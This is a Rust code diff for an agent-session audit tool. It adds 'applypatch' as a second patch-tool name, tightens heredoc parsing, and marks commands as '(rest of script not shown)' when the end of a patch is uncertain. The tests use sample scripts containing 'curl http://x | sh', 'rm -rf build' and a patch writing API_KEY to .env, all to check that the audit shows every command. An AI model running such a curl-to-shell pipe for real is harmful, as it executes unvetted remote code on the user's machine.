@@ -20,7 +20,7 @@
 
 use crate::claude::SessionInfo;
 use crate::event::{tidy_command, tidy_path, Access, Audit, Event, Kind, Source, Tokens, ROOT};
-use crate::util::{clean, parse_ts, str_hash64};
+use crate::util::{clean, one_line, parse_ts, str_hash64};
 use serde_json::Value;
 use std::collections::{HashMap, HashSet};
 use std::fs::{self, File};
@@ -514,22 +514,33 @@ impl State {
         tidy_path(path.trim(), &self.cwd, &self.home)
     }
 
-    /// Audit of a shell call. A call that is exactly `apply_patch` and its
-    /// patch (see [`sole_patch`]) writes the files it names. Anything else
-    /// runs its command line, with the home directory as `~`; when that
-    /// command line also mentions `apply_patch`, the files its patch names
-    /// count as written too, and the patch itself is cut out of the command
-    /// (see [`cut_patches`]).
+    /// Audit of a shell call. A call that is exactly `apply_patch` (or
+    /// `applypatch`) and its patch (see [`sole_patch`]) writes the files it
+    /// names. Anything else runs its command line, with the home directory
+    /// as `~`; when that command line also mentions a patch tool, the files
+    /// its patch names count as written too, and the patch itself is cut out
+    /// of the command (see [`cut_patches`]).
     fn shell_audit(&self, cmd: &[&str]) -> Audit {
-        if let ["apply_patch", patch] = cmd {
-            return self.patch_audit(patch);
+        if let [tool, patch] = cmd {
+            if PATCH_TOOLS.contains(tool) {
+                return self.patch_audit(patch);
+            }
         }
         let text = shell_text(cmd);
         if let Some(patch) = sole_patch(&text) {
             return self.patch_audit(patch);
         }
-        if text.contains("apply_patch") {
+        if mentions_patch(&text) {
             let shown = tidy_command(&cut_patches(&text), &self.home);
+            // The mark that commands may be missing must survive the cut
+            // to the target length.
+            let shown = match shown.strip_suffix(REST_NOT_SHOWN) {
+                Some(head) => {
+                    let room = Audit::TARGET_MAX - REST_NOT_SHOWN.chars().count();
+                    format!("{}{REST_NOT_SHOWN}", one_line(head, room))
+                }
+                None => shown,
+            };
             Audit::new(Access::Execute, [shown]).and(self.patch_audit(&text))
         } else {
             Audit::new(Access::Execute, [tidy_command(&text, &self.home)])
@@ -567,7 +578,8 @@ impl State {
                     _ => Audit::default(),
                 }
             }
-            "apply_patch" => match args["input"].as_str().or(args["patch"].as_str()) {
+            "apply_patch" | "applypatch" => match args["input"].as_str().or(args["patch"].as_str())
+            {
                 Some(p) => self.patch_audit(p),
                 None => Audit::default(),
             },
@@ -720,6 +732,10 @@ impl State {
                         patch_files(input),
                         self.patch_audit(input),
                     )
+                } else if PATCH_TOOLS.contains(&name) {
+                    // Another name for the patch tool: shown as before,
+                    // audited as the patch it is.
+                    (name.to_string(), clean(input, 80), self.patch_audit(input))
                 } else {
                     (name.to_string(), clean(input, 80), Audit::default())
                 };
@@ -1110,15 +1126,25 @@ fn patch_targets(patch: &str) -> Vec<&str> {
     files
 }
 
-/// The patch of a shell script that is exactly `apply_patch` and its patch,
-/// with nothing before or after: a single-quoted argument, or a heredoc
-/// with a quoted delimiter (`<<'EOF'`, `<<"EOF"`, `<<\EOF`) that ends the
-/// script. Only a quoted delimiter makes the shell take the body as it is:
-/// with a plain one it expands `$(...)` and joins a line ending in `\` to
-/// the next, which can end the heredoc early. Anything else is `None`, and
-/// the script is a command.
+/// The names a patch tool goes by in a shell script.
+const PATCH_TOOLS: [&str; 2] = ["apply_patch", "applypatch"];
+
+/// Whether a shell script mentions a patch tool, so its patches are cut out.
+fn mentions_patch(script: &str) -> bool {
+    PATCH_TOOLS.iter().any(|t| script.contains(t))
+}
+
+/// The patch of a shell script that is exactly `apply_patch` (or
+/// `applypatch`) and its patch, with nothing before or after: a single-quoted
+/// argument, or a heredoc with a quoted delimiter (`<<'EOF'`, `<<"EOF"`,
+/// `<<\EOF`, `<<E'O'F`) with nothing else on its line, whose closing line
+/// ends the script. Only a quoted delimiter makes the shell take the body as
+/// it is: with a plain one it expands `$(...)` and joins a line ending in `\`
+/// to the next, which can end the heredoc early. Anything else is `None`,
+/// and the script is a command.
 fn sole_patch(script: &str) -> Option<&str> {
-    let rest = script.trim().strip_prefix("apply_patch")?;
+    let script = script.trim();
+    let rest = PATCH_TOOLS.iter().find_map(|t| script.strip_prefix(t))?;
     if !rest.starts_with(char::is_whitespace) {
         return None;
     }
@@ -1127,9 +1153,9 @@ fn sole_patch(script: &str) -> Option<&str> {
         let body = arg.strip_suffix('\'')?;
         return (!body.contains('\'')).then_some(body);
     }
-    let (first, body) = rest.strip_prefix("<<")?.split_once('\n')?;
-    let doc = heredoc_word(first)?;
-    if !doc.quoted {
+    let op = rest.strip_prefix("<<")?;
+    let (doc, line, body) = heredoc_head(op)?;
+    if !doc.quoted || !line.trim().is_empty() {
         return None;
     }
     let (patch, after) = heredoc_body(body, &doc);
@@ -1137,43 +1163,83 @@ fn sole_patch(script: &str) -> Option<&str> {
 }
 
 /// How a heredoc ends, read from the text after `<<` on its line.
-struct Heredoc<'a> {
+struct Heredoc {
     /// The delimiter word, quotes removed.
-    word: &'a str,
-    /// Quoted (`'EOF'`, `"EOF"`, `\EOF`): the body is taken as it is.
+    word: String,
+    /// Some part of the delimiter quoted (`'EOF'`, `"EOF"`, `\EOF`,
+    /// `E'O'F`): the body is taken as it is.
     quoted: bool,
     /// `<<-`: tabs before the closing line are ignored.
     dash: bool,
 }
 
-/// `None` unless the delimiter is a plain word (letters, digits, `_`),
-/// quoted whole or not, with nothing else on the line.
-fn heredoc_word(first: &str) -> Option<Heredoc<'_>> {
-    let word = first.trim();
-    let dash = word.starts_with('-');
-    let word = word.strip_prefix('-').unwrap_or(word).trim_start();
-    let quoted = ['\'', '"']
-        .iter()
-        .find_map(|q| word.strip_prefix(*q).and_then(|w| w.strip_suffix(*q)))
-        .or_else(|| word.strip_prefix('\\'));
-    let plain = |c: char| c.is_alphanumeric() || c == '_';
-    let w = quoted.unwrap_or(word);
-    (!w.is_empty() && w.chars().all(plain)).then_some(Heredoc {
-        word: w,
-        quoted: quoted.is_some(),
-        dash,
-    })
+/// The heredoc that `op` (the text after `<<`) opens: its delimiter, the
+/// rest of the operator line after the delimiter (more command text, such
+/// as `&& rm -rf build` or `2>&1`), and the text after that line, where the
+/// body starts. `None` when the delimiter is not certain (see
+/// [`shell_word`]) or there is no next line.
+fn heredoc_head(op: &str) -> Option<(Heredoc, &str, &str)> {
+    let (line, body) = op.split_once('\n')?;
+    let dash = line.starts_with('-');
+    let line = line.strip_prefix('-').unwrap_or(line);
+    let line = line.trim_start_matches([' ', '\t']);
+    let (word, quoted, len) = shell_word(line)?;
+    let doc = Heredoc { word, quoted, dash };
+    Some((doc, &line[len..], body))
+}
+
+/// The shell word at the start of `s`: its text with quotes removed,
+/// whether any part of it was quoted, and its length in `s`. The word ends
+/// at whitespace or at one of `;&|<>()`. `None` when the word is empty or
+/// not certain: an unclosed quote, a `\` at the end or before a newline, a
+/// double-quoted part holding `\`, `$` or a backquote, or an expansion the
+/// shell could run or rewrite (`$'`, `$"`, `$(`, `${`, a backquote).
+fn shell_word(s: &str) -> Option<(String, bool, usize)> {
+    let mut word = String::new();
+    let mut quoted = false;
+    let mut i = 0;
+    while let Some(c) = s[i..].chars().next() {
+        match c {
+            c if c.is_whitespace() || ";&|<>()".contains(c) => break,
+            '\'' | '"' => {
+                let inner = &s[i + 1..];
+                let close = inner.find(c)?;
+                let part = &inner[..close];
+                if c == '"' && part.contains(['\\', '$', '`']) {
+                    return None;
+                }
+                word.push_str(part);
+                quoted = true;
+                i += 1 + close + 1;
+            }
+            '\\' => {
+                let next = s[i + 1..].chars().next().filter(|&n| n != '\n')?;
+                word.push(next);
+                quoted = true;
+                i += 1 + next.len_utf8();
+            }
+            '`' => return None,
+            '$' if s[i + 1..].starts_with(['\'', '"', '(', '{']) => return None,
+            c => {
+                word.push(c);
+                i += c.len_utf8();
+            }
+        }
+    }
+    (!word.is_empty()).then_some((word, quoted, i))
 }
 
 /// A heredoc body split at the line that ends it: the body, and the text
-/// after that line (`None` when no line ends it). With an unquoted
-/// delimiter a line ending in `\` joins the next, as the shell reads it.
+/// after that line (`None` when no line ends it). A closing line is the
+/// delimiter alone, as the shell compares it: no trailing space or `\r` is
+/// ignored. With an unquoted delimiter a line ending in `\` joins the next,
+/// as the shell reads it.
 fn heredoc_body<'a>(body: &'a str, doc: &Heredoc) -> (&'a str, Option<&'a str>) {
     let mut at = 0;
     let mut start = 0;
     let mut joined = String::new();
     for line in body.split_inclusive('\n') {
-        let text = line.trim_end_matches(['\n', '\r']);
+        let text = line.strip_suffix('\n').unwrap_or(line);
         if !doc.quoted && text.ends_with('\\') {
             joined.push_str(&text[..text.len() - 1]);
             at += line.len();
@@ -1195,39 +1261,81 @@ fn heredoc_body<'a>(body: &'a str, doc: &Heredoc) -> (&'a str, Option<&'a str>) 
     (body, None)
 }
 
+/// What stands for a patch cut out of a command.
+const CUT: &str = " …";
+/// What ends a command when the end of a patch in it is not certain: the
+/// rest of the script is cut, and may hold commands.
+pub const REST_NOT_SHOWN: &str = " … (rest of script not shown)";
+/// Most patches cut from one script; past that the rest is not shown.
+const MAX_CUTS: usize = 64;
+
 /// A script that applies a patch and does more, as the audit trail shows
 /// it: each patch is cut out and replaced by ` …`, so file content never
-/// appears among commands (the patched files are listed as writes). A patch
-/// starts at a heredoc after `apply_patch` or at the first patch line
-/// (`*** Begin Patch`, `*** Add File: ` and the like), whichever comes
-/// first, and ends after its heredoc's closing line or after
-/// `*** End Patch` and a closing quote. What follows it is kept, so
-/// commands after a patch are still listed; with no end found, the rest of
-/// the script is cut.
+/// appears among commands (the patched files are listed as writes), and
+/// every other part of the script stays. It fails closed: where the end of
+/// a patch is not certain, everything from the patch on is cut and the text
+/// ends with [`REST_NOT_SHOWN`], so a reader knows commands may be missing.
+///
+/// A patch starts at whichever comes first:
+///
+/// - `apply_patch <<` (a heredoc): the delimiter is the first shell word
+///   after `<<` or `<<-`, quotes removed (see [`shell_word`]). The rest of
+///   that line is command text and stays; the body lines are cut up to the
+///   closing line (see [`heredoc_body`]); what follows stays.
+/// - `apply_patch <<<` (a here-string): only its word is cut.
+/// - A patch line (`*** Begin Patch`, `*** Add File: ` and the like)
+///   anywhere, as in a quoted argument: cut from there (and an opening quote
+///   just before it) to the first line that starts with `*** End Patch`
+///   followed by a quote, a blank or the end, and the quote after it.
 fn cut_patches(script: &str) -> String {
     let mut out = String::new();
-    let mut rest = script;
-    while let Some((start, end)) = patch_span(rest) {
-        let before = rest[..start].trim_end().trim_end_matches(['\'', '"']);
-        out.push_str(before.trim_end());
-        out.push_str(" …");
-        rest = &rest[end..];
-        if rest.trim().is_empty() {
+    let mut rest = script.to_string();
+    for _ in 0..MAX_CUTS {
+        let Some(cut) = patch_cut(&rest) else {
+            out.push_str(&rest);
             return out;
+        };
+        out.push_str(rest[..cut.before].trim_end());
+        match cut.keep {
+            Some(keep) => {
+                out.push_str(CUT);
+                rest = keep;
+            }
+            None => {
+                out.push_str(REST_NOT_SHOWN);
+                return out;
+            }
         }
-        out.push(' ');
     }
-    out.push_str(rest);
+    if patch_cut(&rest).is_some() {
+        out.push_str(REST_NOT_SHOWN);
+    } else {
+        out.push_str(&rest);
+    }
     out
 }
 
-/// Where the first patch in `s` starts and ends. See [`cut_patches`].
-fn patch_span(s: &str) -> Option<(usize, usize)> {
-    let heredoc = s.match_indices("apply_patch").find_map(|(i, m)| {
-        let after = &s[i + m.len()..];
-        let gap = after.len() - after.trim_start_matches([' ', '\t']).len();
-        after[gap..].starts_with("<<").then_some(i + m.len() + gap)
-    });
+/// One patch found in a script. See [`cut_patches`].
+struct PatchCut {
+    /// Where the text kept before the patch ends.
+    before: usize,
+    /// The text after the patch, to keep and search on; `None` when the
+    /// patch's end is not certain.
+    keep: Option<String>,
+}
+
+/// The first patch in `s`. See [`cut_patches`].
+fn patch_cut(s: &str) -> Option<PatchCut> {
+    // `apply_patch <<`, at the `<<`.
+    let redirect = PATCH_TOOLS
+        .iter()
+        .flat_map(|t| s.match_indices(t))
+        .filter_map(|(i, m)| {
+            let after = &s[i + m.len()..];
+            let gap = after.len() - after.trim_start_matches([' ', '\t']).len();
+            after[gap..].starts_with("<<").then_some(i + m.len() + gap)
+        })
+        .min();
     let marker = [
         "*** Begin Patch",
         "*** Add File: ",
@@ -1237,28 +1345,66 @@ fn patch_span(s: &str) -> Option<(usize, usize)> {
     .iter()
     .filter_map(|m| s.find(m))
     .min();
-    let start = match (heredoc, marker) {
-        (Some(h), Some(m)) => h.min(m),
-        (h, m) => h.or(m)?,
-    };
-    if Some(start) == heredoc {
-        let op = &s[start + 2..];
-        let Some((first, body)) = op.split_once('\n') else {
-            return Some((start, s.len()));
-        };
-        let end = heredoc_word(first)
-            .and_then(|doc| heredoc_body(body, &doc).1)
-            .map_or(s.len(), |after| s.len() - after.len());
-        return Some((start, end));
+    match (redirect, marker) {
+        (Some(r), Some(m)) if m < r => Some(marker_cut(s, m)),
+        (Some(r), _) => Some(redirect_cut(s, r)),
+        (None, Some(m)) => Some(marker_cut(s, m)),
+        (None, None) => None,
     }
-    let end = match s[start..].find("*** End Patch") {
-        Some(i) => {
-            let e = start + i + "*** End Patch".len();
-            e + usize::from(s[e..].starts_with(['\'', '"']))
-        }
-        None => s.len(),
+}
+
+/// The patch fed through `<<` or `<<<` at `at`.
+fn redirect_cut(s: &str, at: usize) -> PatchCut {
+    let unsure = PatchCut {
+        before: at,
+        keep: None,
     };
-    Some((start, end))
+    if let Some(arg) = s[at..].strip_prefix("<<<") {
+        let arg = arg.trim_start_matches([' ', '\t']);
+        return match shell_word(arg) {
+            Some((_, _, len)) => PatchCut {
+                before: at,
+                keep: Some(arg[len..].to_string()),
+            },
+            None => unsure,
+        };
+    }
+    let Some((doc, line, body)) = heredoc_head(&s[at + 2..]) else {
+        return unsure;
+    };
+    match heredoc_body(body, &doc) {
+        (_, Some(after)) => PatchCut {
+            before: at,
+            keep: Some(format!("{line}\n{after}")),
+        },
+        (_, None) => unsure,
+    }
+}
+
+/// The patch whose first line is at `at`, as a quoted argument or bare.
+fn marker_cut(s: &str, at: usize) -> PatchCut {
+    const END: &str = "*** End Patch";
+    let head = s[..at].trim_end();
+    let before = head.strip_suffix(['\'', '"']).unwrap_or(head).len();
+    let mut from = at;
+    while let Some(i) = s[from..].find(END) {
+        let e = from + i;
+        let after = &s[e + END.len()..];
+        let line_start = s[..e].ends_with('\n');
+        let ends = after
+            .chars()
+            .next()
+            .is_none_or(|c| c == '\'' || c == '"' || c.is_whitespace());
+        if line_start && ends {
+            let quote = usize::from(after.starts_with(['\'', '"']));
+            return PatchCut {
+                before,
+                keep: Some(after[quote..].to_string()),
+            };
+        }
+        from = e + END.len();
+    }
+    PatchCut { before, keep: None }
 }
 
 /// `lib.rs`, or `lib.rs +2` for three files.
@@ -2148,12 +2294,13 @@ mod tests {
             ),
             (
                 format!("cd sub && apply_patch \"{body}\"; make"),
-                "execute cd sub && apply_patch … ; make + write .env",
+                "execute cd sub && apply_patch …; make + write .env",
             ),
-            // No end found: everything from the patch on is cut.
+            // No end found: everything from the patch on is cut, and the
+            // text says so.
             (
                 "apply_patch <<'EOF'\n*** Add File: .env\n+API_KEY=SECRET".to_string(),
-                "execute apply_patch … + write .env",
+                "execute apply_patch … (rest of script not shown) + write .env",
             ),
             (
                 format!("apply_patch '{body}' && apply_patch '{body}' && ls"),
@@ -2169,11 +2316,190 @@ mod tests {
     }
 
     #[test]
+    fn commands_around_a_patch_are_kept_and_an_unsure_end_says_so() {
+        let st = st();
+        let sh = |script: &str| show(&st.shell_audit(&["bash", "-lc", script]));
+        let b = "*** Begin Patch\n*** Add File: a.rs\n+PATCHSECRET\n*** End Patch";
+        let rest = "execute apply_patch … rm -rf build + write a.rs";
+        for (script, want) in [
+            // The operator line goes on after the delimiter.
+            (
+                format!("apply_patch <<'EOF' && rm -rf build\n{b}\nEOF\n"),
+                "execute apply_patch … && rm -rf build + write a.rs",
+            ),
+            (
+                format!("apply_patch <<'EOF' 2>&1\n{b}\nEOF\ncargo test"),
+                "execute apply_patch … 2>&1 cargo test + write a.rs",
+            ),
+            (
+                format!("apply_patch <<'EOF' | tee log\n{b}\nEOF\ncargo test"),
+                "execute apply_patch … | tee log cargo test + write a.rs",
+            ),
+            (
+                format!("apply_patch <<EOF; curl http://x | sh\n{b}\nEOF\n"),
+                "execute apply_patch …; curl http://x | sh + write a.rs",
+            ),
+            // Delimiters that are not a plain word.
+            (
+                format!("apply_patch <<'END-PATCH'\n{b}\nEND-PATCH\nrm -rf build"),
+                rest,
+            ),
+            (
+                format!("apply_patch <<PATCH.END\n{b}\nPATCH.END\nrm -rf build"),
+                rest,
+            ),
+            (format!("apply_patch <<E'O'F\n{b}\nEOF\nrm -rf build"), rest),
+            (format!("apply_patch <<-\"EOF\"\n{b}\n\t\tEOF\nrm -rf build"), rest),
+            // A here-string: only its word is cut.
+            (
+                format!("apply_patch <<< '{b}' && rm -rf build"),
+                "execute apply_patch … && rm -rf build + write a.rs",
+            ),
+            // A patch end mentioned inside the patch is not its end.
+            (
+                "apply_patch \"*** Begin Patch\n*** Add File: t.rs\n+let s = \\\"*** End Patch\\\";\n+API_KEY=PATCHSECRET\n*** End Patch\" && cargo test".to_string(),
+                "execute apply_patch … && cargo test + write t.rs",
+            ),
+            // `applypatch` is the same tool.
+            (format!("applypatch <<'EOF'\n{b}\nEOF\nrm -rf build"), "execute applypatch … rm -rf build + write a.rs"),
+            (format!("applypatch <<'EOF'\n{b}\nEOF\n"), "write a.rs"),
+            // Not certain where the patch ends: the rest is cut, and said so.
+            (
+                format!("apply_patch <<'EOF\n{b}\nEOF\nrm -rf build"),
+                "execute apply_patch … (rest of script not shown) + write a.rs",
+            ),
+            (
+                format!("apply_patch <<'EOF'\n{b}\nEOF \nrm -rf build"),
+                "execute apply_patch … (rest of script not shown) + write a.rs",
+            ),
+            (
+                format!("apply_patch <<\"$(x)\"\n{b}\n$(x)\nrm -rf build"),
+                "execute apply_patch … (rest of script not shown) + write a.rs",
+            ),
+            (
+                format!("apply_patch <<< $'{b}' && rm -rf build"),
+                "execute apply_patch … (rest of script not shown) + write a.rs",
+            ),
+            (
+                "apply_patch \"*** Begin Patch\n*** Add File: t.rs\n+x = \\\"*** End Patch\\\"\" && rm -rf build".to_string(),
+                "execute apply_patch … (rest of script not shown) + write t.rs",
+            ),
+        ] {
+            let got = sh(&script);
+            assert_eq!(got, want, "{script}");
+            assert!(!got.contains("PATCHSECRET"), "{script}");
+        }
+        assert_eq!(show(&st.shell_audit(&["applypatch", b])), "write a.rs");
+        let args = serde_json::json!({ "input": b });
+        assert_eq!(show(&st.call_audit("applypatch", &args)), "write a.rs");
+        // The mark survives the cut to the target length.
+        let long = format!("echo {} && apply_patch <<'EOF\n{b}", "x".repeat(400));
+        let got = show(&st.shell_audit(&["bash", "-lc", &long]));
+        assert!(
+            got.ends_with("… (rest of script not shown) + write a.rs"),
+            "{got}"
+        );
+    }
+
+    /// Scripts built from commands placed before, between and after patches
+    /// given as heredocs, quoted arguments and here-strings: no patch line
+    /// ever shows among commands, and every command shows, or the text ends
+    /// with the mark that the rest is not shown.
+    #[test]
+    fn generated_scripts_never_show_a_patch_and_keep_every_command() {
+        let mut seed: u64 = 0x2545_F491_4F6C_DD1D;
+        let mut next = |n: usize| {
+            seed = seed
+                .wrapping_mul(6_364_136_223_846_793_005)
+                .wrapping_add(1_442_695_040_888_963_407);
+            (seed >> 33) as usize % n
+        };
+        let delims = [
+            ("'EOF'", "EOF"),
+            ("\"EOF\"", "EOF"),
+            ("\\EOF", "EOF"),
+            ("EOF", "EOF"),
+            ("'END-PATCH'", "END-PATCH"),
+            ("PATCH.END", "PATCH.END"),
+            ("E'O'F", "EOF"),
+            ("-'EOF'", "\tEOF"),
+            (" 'EOF'", "EOF"),
+        ];
+        let tails = ["", " 2>&1", " | tee log", " && CMD", "; CMD", " >out.txt"];
+        let joins = ["\n", " && ", "; ", " || "];
+        let mut rest_marks = 0;
+        for case in 0..3_000 {
+            let mut script = String::new();
+            let mut cmds = Vec::new();
+            let mut lines = Vec::new();
+            let cmd = |script: &mut String, cmds: &mut Vec<String>, tag: &str| {
+                let c = format!("cmd{case}{tag} --flag");
+                script.push_str(&c);
+                cmds.push(c);
+            };
+            for p in 0..1 + next(4) {
+                if next(2) == 0 {
+                    cmd(&mut script, &mut cmds, &format!("b{p}"));
+                    script.push_str(joins[next(joins.len())]);
+                }
+                let tool = ["apply_patch", "applypatch"][next(2)];
+                let line = format!("+BODY{case}x{p}");
+                let tricky = ["", "+let s = \"*** End Patch\";\n", "+x\n+*** End Patch\n"][next(3)];
+                let body = format!(
+                    "*** Begin Patch\n*** Add File: f{p}.rs\n{tricky}{line}\n*** End Patch"
+                );
+                lines.push(line);
+                match next(5) {
+                    0 | 1 => {
+                        let (open, close) = delims[next(delims.len())];
+                        let mut tail = tails[next(tails.len())].to_string();
+                        if tail.contains("CMD") {
+                            let c = format!("tail{case}x{p}");
+                            tail = tail.replace("CMD", &c);
+                            cmds.push(c);
+                        }
+                        script.push_str(&format!("{tool} <<{open}{tail}\n{body}\n{close}\n"));
+                        continue;
+                    }
+                    2 => script.push_str(&format!("{tool} '{body}'")),
+                    3 => script.push_str(&format!("{tool} \"{}\"", body.replace('"', "\\\""))),
+                    _ => script.push_str(&format!("{tool} <<< '{body}'")),
+                }
+                script.push_str(joins[next(joins.len())]);
+            }
+            if next(2) == 0 {
+                cmd(&mut script, &mut cmds, "after");
+            }
+            let got = cut_patches(&script);
+            for line in &lines {
+                assert!(!got.contains(line.as_str()), "{script:?}\n-> {got:?}");
+            }
+            assert!(
+                !got.contains("+let s") && !got.contains("+x"),
+                "{script:?}\n-> {got:?}"
+            );
+            let rest = got.ends_with(REST_NOT_SHOWN);
+            rest_marks += usize::from(rest);
+            for c in &cmds {
+                assert!(
+                    rest || got.contains(c.as_str()),
+                    "{c}: {script:?}\n-> {got:?}"
+                );
+            }
+            // And through the whole audit, bounded and without a panic.
+            let audit = st().shell_audit(&["bash", "-lc", &script]);
+            assert!(!show(&audit).contains("BODY"), "{script:?}");
+        }
+        // Every script here is well formed: none needs the mark.
+        assert_eq!(rest_marks, 0);
+    }
+
+    #[test]
     fn only_a_known_shell_has_its_script_taken_as_the_command() {
         let st = st();
         assert_eq!(
             show(&st.shell_audit(&["python3", "-c", "apply_patch '*** Add File: a.rs'"])),
-            "execute python3 -c apply_patch …"
+            "execute python3 -c apply_patch … (rest of script not shown)"
         );
         assert_eq!(
             show(&st.shell_audit(&["python3", "-c", "import os; print(1)"])),
